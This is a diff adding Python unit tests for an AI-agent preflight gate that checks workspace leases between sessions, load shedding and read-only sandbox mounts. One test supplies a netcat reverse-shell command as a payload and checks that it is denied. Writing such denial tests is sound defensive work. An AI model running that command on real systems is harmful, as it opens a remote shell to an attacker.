@@ -303,6 +303,140 @@ class TestCliCommandAndControlPlane(unittest.TestCase):
             if rust_bin is not None:
                 self.assertTrue(ver["dual_verified"])
 
+    def test_preflight_unified_agent_automation_gate_and_sangha_sqlite_leases(self):
+        import sqlite3
+        from gate_lite.sangha_bridge import fetch_live_sangha_leases, normalize_sangha_chat_leases
+
+        now = time.time()
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            lak = root / "lakshmi"
+            lak.mkdir()
+
+            def set_lak(h: float, e: float, s: float = 0.95):
+                (lak / "latest.json").write_text(
+                    json.dumps(
+                        {
+                            "written_at": now,
+                            "snapshot": {
+                                "harmony_score": h,
+                                "dims": {"responsiveness": {"score": 0.9}, "stability": {"score": s}, "energy": {"score": e}},
+                            },
+                        }
+                    ),
+                    encoding="utf-8",
+                )
+
+            db_path = root / "ide_chat.db"
+            con = sqlite3.connect(str(db_path))
+            con.execute(
+                "CREATE TABLE leases (resource TEXT PRIMARY KEY, owner_cid TEXT, owner_alias TEXT, intent TEXT, acquired_at TEXT, expires_at TEXT)"
+            )
+            future_iso = time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime(now + 1800))
+            con.execute(
+                "INSERT INTO leases VALUES (?, ?, ?, ?, ?, ?)",
+                ("repo:VALKYRIE", "2c763856-f0ae-46e7-8e09-07d0e87920c6", "session2", "Wave E4-A", "2026-11-28T20:00:00Z", future_iso),
+            )
+            con.commit()
+            con.close()
+
+            claims, feed = fetch_live_sangha_leases(db_path=db_path)
+            self.assertTrue(feed["feed_ok"])
+            self.assertEqual(feed["source"], "sqlite_ro")
+            self.assertEqual(feed["active_leases"], 1)
+            self.assertTrue(any(c["scope"].endswith("/VALKYRIE") for c in claims))
+
+            hw_claims = normalize_sangha_chat_leases(
+                [{"resource": "colab:clmc428", "owner_alias": "session2", "owner_cid": "2c763856"}]
+            )
+            self.assertEqual(hw_claims[0]["scope"], "/resource/colab/clmc428")
+
+            set_lak(0.58, 0.25)  # conserve regime
+            with patch("gate_lite.sangha_bridge.DEFAULT_SANGHA_DB", db_path):
+                # Exit 0: disjoint repo + safe payload + kekkai-auto skips Huginn-3 in conserve
+                rc, out, _ = _run_ctl(
+                    [
+                        "preflight",
+                        "--agent",
+                        "@session3",
+                        "--rw",
+                        "/home/lucas/Desktop/front burner/repos/MANDALA_OS",
+                        "--payload-ref",
+                        "echo ok",
+                        "--strict",
+                        "--kekkai-auto",
+                        "--live-sangha",
+                        "--lakshmi-dir",
+                        str(lak),
+                    ]
+                )
+                self.assertEqual(rc, 0)
+                d0 = json.loads(out)
+                self.assertEqual(d0["schema"], "mandala.preflight.v1")
+                self.assertTrue(d0["allowed"])
+                self.assertTrue(d0["kekkai"]["skipped"])
+                self.assertTrue(d0["sangha"]["sangha_feed"]["feed_ok"])
+
+                # Exit 3: peer attempts write inside leased repo:VALKYRIE
+                rc, out, _ = _run_ctl(
+                    [
+                        "preflight",
+                        "--agent",
+                        "@session3",
+                        "--rw",
+                        "/home/lucas/Desktop/front burner/repos/VALKYRIE/train.py",
+                        "--live-sangha",
+                        "--lakshmi-dir",
+                        str(lak),
+                    ]
+                )
+                self.assertEqual(rc, 3)
+                d3 = json.loads(out)
+                self.assertFalse(d3["allowed"])
+                self.assertEqual(d3["reason"], "scope_occupied")
+                self.assertEqual(d3["occupied"]["occupant"], "@session2")
+
+                # Exit 0: lease owner (by cid8) allowed to write own leased repo
+                rc, out, _ = _run_ctl(
+                    [
+                        "preflight",
+                        "--agent",
+                        "2c763856",
+                        "--rw",
+                        "/home/lucas/Desktop/front burner/repos/VALKYRIE/train.py",
+                        "--live-sangha",
+                        "--lakshmi-dir",
+                        str(lak),
+                    ]
+                )
+                self.assertEqual(rc, 0)
+
+                # Exit 2: strict policy denial (reverse shell)
+                rc, out, _ = _run_ctl(
+                    [
+                        "preflight",
+                        "--agent",
+                        "@session3",
+                        "--payload-ref",
+                        "nc -e /bin/sh 10.0.0.1 4444",
+                        "--strict",
+                        "--lakshmi-dir",
+                        str(lak),
+                    ]
+                )
+                self.assertEqual(rc, 2)
+                self.assertEqual(json.loads(out)["reason"], "policy_denied")
+
+                # Exit 4: critical homeostasis + WM_ACTUATION=1 sheds load; WM_ACTUATION=0 allows
+                set_lak(0.30, 0.15, s=0.45)
+                with patch.dict(os.environ, {"WM_ACTUATION": "1"}):
+                    rc, out, _ = _run_ctl(["preflight", "--agent", "@session3", "--lakshmi-dir", str(lak)])
+                    self.assertEqual(rc, 4)
+                    self.assertEqual(json.loads(out)["reason"], "homeostatic_shed_load")
+                with patch.dict(os.environ, {"WM_ACTUATION": "0"}):
+                    rc, out, _ = _run_ctl(["preflight", "--agent", "@session3", "--lakshmi-dir", str(lak)])
+                    self.assertEqual(rc, 0)
+
 
 @unittest.skipUnless(
     REAL_TESTS
@@ -460,6 +594,34 @@ class TestLiveFirecrackerOrchestratorExec(unittest.TestCase):
             self.assertTrue(dual["trusted"], dual)
             if rust_bin is not None:
                 self.assertTrue(dual["dual_verified"])
+
+            # 3. Multi-KB virtio-blk (>4 KiB auto threshold): kernel MS_RDONLY on rw=False & DMA writeback on rw=True
+            if (DEFAULT_SNAP_DIR / "ws_template.ext4").is_file():
+                s_blk_ro = orch.pass_("tenant", agent, policy={"mode": "default"})
+                ws_blk_ro = orch.workspaces_dir / s_blk_ro["slot_id"]
+                (ws_blk_ro / "big.bin").write_bytes(b"R" * 16384)
+                r_blk_ro = orch.exec_(
+                    "tenant",
+                    s_blk_ro["slot_id"],
+                    json.dumps({"program": "/bin/sh", "args": ["-c", "echo mut > big.bin"], "rw": False}),
+                    token=s_blk_ro["token"],
+                )
+                self.assertNotEqual(r_blk_ro["exit"], 0, "MS_RDONLY ext4 mount must refuse guest writes")
+                self.assertEqual((ws_blk_ro / "big.bin").read_bytes(), b"R" * 16384)
+                orch.terminate("tenant", s_blk_ro["slot_id"])
+
+                s_blk_rw = orch.pass_("tenant", agent, policy={"mode": "default"})
+                ws_blk_rw = orch.workspaces_dir / s_blk_rw["slot_id"]
+                (ws_blk_rw / "big.bin").write_bytes(b"W" * 65536)
+                r_blk_rw = orch.exec_(
+                    "tenant",
+                    s_blk_rw["slot_id"],
+                    json.dumps({"program": "/bin/cp", "args": ["big.bin", "copied.bin"], "rw": True}),
+                    token=s_blk_rw["token"],
+                )
+                self.assertEqual(r_blk_rw["exit"], 0)
+                self.assertEqual((ws_blk_rw / "copied.bin").read_bytes(), b"W" * 65536)
+                orch.terminate("tenant", s_blk_rw["slot_id"])
 
 
 if __name__ == "__main__":
